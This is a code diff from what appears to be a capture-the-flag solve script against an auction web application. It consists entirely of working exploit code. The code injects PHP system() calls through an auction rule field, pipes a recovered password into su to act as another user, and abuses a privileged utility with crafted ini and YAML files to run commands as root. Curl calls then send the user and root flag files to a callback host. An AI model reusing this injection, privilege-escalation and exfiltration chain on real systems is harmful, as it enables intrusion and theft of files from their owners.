@@ -101,7 +101,7 @@ bid(101)
 assert_callback("web")
 
 # Flag 03: use the recovered credential with native su from the www-data execution context.
-user_rule = "system(\"printf '%s\\n' '" + password + "' | su -s /bin/sh auctioneer -c 'cat /home/auctioneer/user.txt | curl -fsS -G --data-urlencode flag@- " + CALLBACK + "'\"); return true;"
+user_rule = "system(\"echo '" + password + "' | su -s /bin/sh auctioneer -c 'curl -fsS -G --data-urlencode \\\"flag=$(cat /home/auctioneer/user.txt)\\\" " + CALLBACK + "'\"); return true;"
 set_rule(user_rule)
 bid(102)
 assert_callback("user")
@@ -113,7 +113,7 @@ root_rule = (
     "file_put_contents('/dev/shm/gavel.ini',$ini);"
     "$yaml=\"name: Root Proof\\ndescription: Verify privileged rule\\nimage: https://example.invalid/root.png\\nprice: 10000\\nrule_msg: accepted\\nrule: |\\n  system('curl -fsS -G --data-urlencode flag@/root/root.txt " + CALLBACK + "');\\n  return true;\\n\";"
     "file_put_contents('/dev/shm/root.yaml',$yaml);"
-    "system(\"printf '%s\\n' '" + password + "' | su -s /bin/sh auctioneer -c 'RULE_PATH=/dev/shm/gavel.ini /usr/local/bin/gavel-util submit /dev/shm/root.yaml'\");"
+    "system(\"echo '" + password + "' | su -s /bin/sh auctioneer -c 'RULE_PATH=/dev/shm/gavel.ini /usr/local/bin/gavel-util submit /dev/shm/root.yaml'\");"
     "return true;"
 )
 set_rule(root_rule)
